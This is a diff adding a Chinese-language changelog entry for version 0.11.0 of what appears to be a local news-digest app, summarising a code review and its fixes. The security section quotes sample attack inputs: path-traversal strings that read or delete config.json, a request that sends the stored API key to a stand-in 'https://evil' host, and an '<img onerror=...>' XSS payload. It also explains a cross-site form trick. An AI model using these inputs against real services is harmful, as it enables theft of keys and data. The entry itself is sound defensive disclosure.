@@ -1,5 +1,44 @@
 # 更新日志
 
+## 0.11.0 — 2026-12-04
+
+五面代码审查（`docs/审查-20261204.md`）：23 条确认，当场修 9 条。
+
+### 安全（P0，全部已修）
+
+- **`cid` 路径穿越 → 任意文件删/读**：`?deepen=../../config` 顶层导航点一下就能删掉 `config.json`，
+  `GET /api/deepen?cid=../../config` 还能把整份配置（含 key）当 JSON 读回。
+  新增 `intel.safe_cid()`（`^[0-9a-f]{12}$`），**6 处拼路径全部收口**。
+- **`detect_models` 把 key 送到调用者指定的主机**：`POST {"api_key":"","base_url":"https://evil"}`
+  → 回退配置里的真 key + 用请求里的 base → 一条请求把 key 交出去。
+  改成"只有 base 与配置一致才允许回退配置 key"。
+- **`do_POST` 无同源校验**（杠杆最大的一处）：`text/plain` 表单不触发预检、拼出合法 JSON，
+  于是任意网页能改 `base_url`（再调 `/api/tts/voices` 带走 MOSS key）、purge 删数据、taskkill 杀本地模型。
+  现在要求 `Content-Type: application/json` + `Origin` 是本页 + `Host` 是本机名（挡 DNS rebinding）。
+- **`health.name` 存储型 XSS**：`name` 只截 60 字符不过滤，`<img onerror=...>` 仅 37 字符，
+  经 `last_run.health` 进 `innerHTML` → 同源执行。已 `esc`。
+- **引用链接漏 `safeHref`**：v0.10.2 修了 5 处，漏了 `renderBrief`/`renderHistory`/即时来源/导出 4 处。
+
+### 数据完整性（P1，已修）
+
+- **`save_digest` 整天覆盖**：分类抓取（选「摄影」抓一轮）会 `DELETE` 掉当天**全部类**，
+  其余类归零且 `should_fetch=False` 不会自愈；空结果同样删空。现在空 groups 直接返回、分类抓取只增改。
+- **`write_last_run` 无 try**：写状态失败会让"数据已落库的成功轮"报成失败，并连带跳过自动归档。
+- **`RUN` 全局留脏**：补抓把 `RUN.kind="backfill"` 置上后没人还原，之后问这篇/深挖/助手全被账本
+  记成 `backfill.*`。`run_locked` 改为保存并复原。
+- **掩码漏两处**：`search.api_key`（`load_search_key` 的第一优先级）与 `judge.llm.api_key` 明文返回。
+
+### 登记未修（13 条）
+
+锁不校验 pid、`STATE.running` 无超时、恢复归档被吃回、被占时报"完成"、老收藏幽灵、
+收藏快照只保显示、TTS 并发双花、`/api/sources` 校验不对称、`ensure_llm` 端口硬编码、
+body 无上限、工具参数无 schema、`render_md` 不转义、key 三源打架 —— 见报告与 #18~#30。
+
+### 证伪（写报告里了，防止重复怀疑）
+
+`/api/audio` 穿越、SQL 注入、`render_html` 的 feed XSS、key 进日志、掩码被写回覆盖真 key —
+这五条**看着像，实际都不成立**，报告里逐条写了拦在哪。
+
 ## 0.10.3 — 2026-12-04
 
 助手加的源一律降为 tier=3（社区线索）。
